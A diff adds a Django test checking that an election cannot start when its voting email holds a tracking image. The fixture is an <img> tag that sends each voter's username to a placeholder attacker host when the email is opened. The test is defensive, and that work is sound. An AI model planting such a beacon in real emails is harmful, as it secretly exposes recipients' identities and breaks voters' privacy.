@@ -180,6 +180,20 @@ class ElectionStartLifecycleTests(TestCase):
         election.refresh_from_db()
         self.assertEqual(election.status, Election.Status.draft)
 
+    def test_start_blocks_a_snapshot_that_could_report_who_opened_the_email(self) -> None:
+        # A snapshot saved before the check existed would otherwise go to every voter at start.
+        election = self._draft_election(voting_email_html='<img src="https://attacker.example/?u={{ username }}">')
+        seed_row(Candidate, election=election, freeipa_username="alice", nominated_by="nominator")
+        for username in ("voter1", "alice", "nominator"):
+            self._member(username)
+
+        with patch("core.freeipa.user.FreeIPAUser.get", return_value=ADMIN_USER):
+            response = self._start(election)
+
+        self._assert_start_blocked(response, expected="could report")
+        election.refresh_from_db()
+        self.assertEqual(election.status, Election.Status.draft)
+
     def test_start_blocks_self_nominating_candidate(self) -> None:
         election = self._draft_election()
         seed_row(Candidate,election=election, freeipa_username="alice", nominated_by="alice")
